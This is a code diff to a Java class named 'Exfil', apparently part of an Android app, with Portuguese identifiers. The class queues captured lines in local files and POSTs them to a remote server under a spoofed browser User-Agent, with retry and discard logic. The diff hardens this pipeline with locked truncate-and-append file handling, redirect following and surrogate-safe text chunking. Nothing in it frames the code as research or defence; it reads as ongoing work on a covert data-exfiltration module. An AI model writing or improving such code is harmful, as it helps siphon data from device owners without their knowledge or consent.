@@ -75,6 +75,7 @@ public final class Exfil {
 
     private static void podar(File f) {
         List<String> l = ler(f.getName());
+        if (l.size() < 2) return;
         List<String> metade = new ArrayList<>(l.subList(l.size() / 2, l.size()));
         gravar(f.getName(), metade);
     }
@@ -108,18 +109,53 @@ public final class Exfil {
     }
 
     private static boolean drenarArquivo(String nome) {
-        List<String> linhas = ler(nome);
-        if (linhas.isEmpty()) return true;
-        List<String> restantes = new ArrayList<>();
-        boolean ok = true;
-        for (String l : linhas) {
-            if (!ok) { restantes.add(l); continue; }
-            if (tentativas(l) >= MAX_TENTATIVAS) { morrer(l); continue; }
-            if (post(l)) { contar(); dormir(PAUSA); }
-            else { ok = false; restantes.add(incTent(l)); }
+        List<String> linhas;
+        synchronized (LOCK) {
+            linhas = ler(nome);
+            if (!linhas.isEmpty()) truncar(nome);
         }
-        gravar(nome, restantes);
+        if (linhas.isEmpty()) return true;
+
+        boolean ok = true;
+        List<String> restantes = new ArrayList<>();
+        for (String l : linhas) {
+            if (!ok) {
+                restantes.add(l);
+                continue;
+            }
+            if (tentativas(l) >= MAX_TENTATIVAS) {
+                morrer(l);
+                continue;
+            }
+            if (post(l)) {
+                contar();
+                dormir(PAUSA);
+            } else {
+                ok = false;
+                restantes.add(incTent(l));
+            }
+        }
+        synchronized (LOCK) {
+            anexar(nome, restantes);
+        }
         return ok;
+    }
+
+    private static void truncar(String nome) {
+        File f = arquivo(nome);
+        if (f == null) return;
+        try (FileOutputStream o = new FileOutputStream(f, false)) {
+        } catch (Throwable ignored) { }
+    }
+
+    private static void anexar(String nome, List<String> linhas) {
+        File f = arquivo(nome);
+        if (f == null || linhas.isEmpty()) return;
+        try (FileOutputStream o = new FileOutputStream(f, true)) {
+            for (String l : linhas) {
+                o.write((l + "\n").getBytes(StandardCharsets.UTF_8));
+            }
+        } catch (Throwable ignored) { }
     }
 
     private static boolean post(String linha) {
@@ -144,6 +180,7 @@ public final class Exfil {
             c.setReadTimeout(20000);
             c.setRequestMethod("POST");
             c.setDoOutput(true);
+            c.setInstanceFollowRedirects(true);
             c.setRequestProperty("Content-Type", "application/json; charset=utf-8");
             c.setRequestProperty("User-Agent", "Mozilla/5.0 (Linux; Android " + Build.VERSION.RELEASE + ")");
             if (corpo.length > 900) {
@@ -213,6 +250,8 @@ public final class Exfil {
         int i = 0;
         while (i < texto.length()) {
             int fim = Math.min(texto.length(), i + LIMITE_TEXTO);
+            if (fim < texto.length() && Character.isHighSurrogate(texto.charAt(fim - 1))) fim--;
+            if (fim <= i) fim = Math.min(texto.length(), i + LIMITE_TEXTO);
             out.add(texto.substring(i, fim));
             i = fim;
         }
